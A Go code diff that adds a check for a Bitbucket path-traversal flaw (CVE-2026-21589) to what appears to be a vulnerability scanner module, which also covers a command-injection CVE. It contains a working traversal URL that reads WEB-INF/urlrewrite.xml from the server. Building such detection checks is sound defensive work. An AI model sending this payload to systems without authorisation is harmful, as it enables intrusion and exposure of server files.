@@ -17,7 +17,13 @@ import (
 
 func init() { engine.Register(Bitbucket{}) }
 
-const ruleBitbucketArchive = "app.bitbucket.cve-2022-36804"
+const (
+	ruleBitbucketArchive  = "app.bitbucket.cve-2022-36804"
+	ruleBitbucketResource = "app.bitbucket.cve-2026-21589"
+	// bitbucketWebResource climbs out of a web resource's folder
+	// (CVE-2026-21589); web.xml is refused there, urlrewrite.xml isn't.
+	bitbucketWebResource = "/s/1.0/_/download/resources/com.atlassian.bitbucket.server.bitbucket-webpack-INTERNAL:avatar/avatar/..::..::..::..::..::WEB-INF::urlrewrite.xml"
+)
 
 // Bitbucket checks Atlassian Bitbucket Server and Data Center for
 // CVE-2022-36804 (7.0 to 8.3, before 7.6.17, 7.17.10, 7.21.4, 8.0.3, 8.1.3,
@@ -31,6 +37,11 @@ const ruleBitbucketArchive = "app.bitbucket.cve-2022-36804"
 // --remote=origin, timed (several delays, with controls): the answer
 // delayed as asked is the finding (firm; only sleep runs).
 //
+// And CVE-2026-21589 (before 9.4.26, 10.2.8 and 10.5.1): a web resource's
+// download path with '::' for '/' climbs out of its folder;
+// WEB-INF/urlrewrite.xml served that way is the finding (certain).
+//
+// It runs on Bitbucket (application-properties' displayName).
 // Validated on 8.0.2 and 8.0.3 in test/labs/bitbucket.
 type Bitbucket struct{}
 
@@ -43,11 +54,20 @@ func (Bitbucket) Meta() engine.Meta {
 		Phase:         engine.PhaseActive,
 		Intrusiveness: engine.Safe,
 		Tags:          []string{"apps", "bitbucket", "atlassian", "java", "cmdi", "rce"},
-		Rules:         []string{ruleBitbucketArchive},
+		Rules:         []string{ruleBitbucketArchive, ruleBitbucketResource},
 	}
 }
 
 func (Bitbucket) Run(ctx context.Context, env *engine.Env) error {
+	props, err := env.HTTP.Get(ctx, env.Target.ResolveReference(&url.URL{Path: "/rest/api/latest/application-properties"}).String())
+	var app struct {
+		DisplayName string `json:"displayName"`
+	}
+	if err != nil || json.Unmarshal(props.Body, &app) != nil || app.DisplayName != "Bitbucket" {
+		return nil
+	}
+	atlassianRead(ctx, env, atlassianFile{rule: ruleBitbucketResource, raw: bitbucketWebResource, direct: "/WEB-INF/urlrewrite.xml",
+		marker: "<urlrewrite", name: "WEB-INF/urlrewrite.xml"}, webResourceHow)
 	list, err := env.HTTP.Get(ctx, env.Target.ResolveReference(&url.URL{Path: "/rest/api/latest/repos", RawQuery: "limit=5"}).String())
 	if err != nil || list.Response.StatusCode != http.StatusOK {
 		return nil
